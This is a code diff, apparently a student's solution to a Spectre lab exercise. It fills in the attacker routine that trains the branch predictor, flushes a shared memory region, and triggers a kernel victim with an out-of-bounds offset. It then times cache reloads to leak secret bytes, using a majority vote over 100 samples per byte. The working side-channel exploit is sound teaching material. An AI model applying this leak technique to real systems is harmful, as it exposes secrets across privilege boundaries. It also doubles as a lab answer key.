@@ -11,6 +11,24 @@
 #include "labspectre.h"
 #include "labspectreipc.h"
 
+#define L2_L3_THRESHOLD 120     // 118 (Threshold from Lab 2: 1.5.txt) + 2
+#define SELECTED_SMALL_OFFSET 0
+
+// Iterates through the frequency array to find which value has the highest count
+int mode(int frequency[], int length) {
+    int max_count = 0;
+    int most_occurring_value = 0;
+
+    for (int i = 0; i < length; i++) {
+        if (frequency[i] > max_count) {
+            max_count = frequency[i];
+            most_occurring_value = i;
+        }
+    }
+
+    return most_occurring_value;
+}
+
 /*
  * call_kernel_part2
  * Performs the COMMAND_PART2 call in the kernel
@@ -48,6 +66,40 @@ int run_attacker(int kernel_fd, char *shared_memory) {
         // [Part 2]- Fill this in!
         // leaked_byte = ??
 
+        // Stores the frequency of each inferred value within a 100-sample window to reduce noise
+        // by selecting the most frequent value
+        int frequency[SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES];
+        memset(frequency, 0, sizeof(frequency));
+
+        for (int i = 0; i < 100; i++) {
+            // Trains the branch predictor to favor the if branch by calling the method with a small offset
+            call_kernel_part2(kernel_fd, shared_memory, SELECTED_SMALL_OFFSET);
+
+            // Evicts the entire 256-page memory region from cache using clflush
+            for (int j = 0; j < SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES; j++) {
+                uintptr_t base_address = (uintptr_t) shared_memory;
+                uintptr_t target_address = (uintptr_t) (base_address + SHD_SPECTRE_LAB_PAGE_SIZE * j);
+                clflush((void *) target_address);
+            }
+
+            // Invokes the victim function to leak a specific secret byte by setting the correct offset
+            call_kernel_part2(kernel_fd, shared_memory, current_offset);
+
+            // Reloads the memory region, timing each access and using the measured latency
+            // to infer the value of the secret
+            for (int j = 0; j < SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES; j++) {
+                uintptr_t base_address = (uintptr_t) shared_memory;
+                uintptr_t target_address = (uintptr_t) (base_address + SHD_SPECTRE_LAB_PAGE_SIZE * j);
+                uint64_t measured_time = time_access((void *) target_address);
+
+                // If the access is below the threshold (i.e., "fast"), it was likely cached from speculative execution
+                if (measured_time < L2_L3_THRESHOLD) {
+                    frequency[j]++;
+                }
+            }
+        }
+
+        leaked_byte = (char) mode(frequency, SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES);
         leaked_str[current_offset] = leaked_byte;
         if (leaked_byte == '\x00') {
             break;
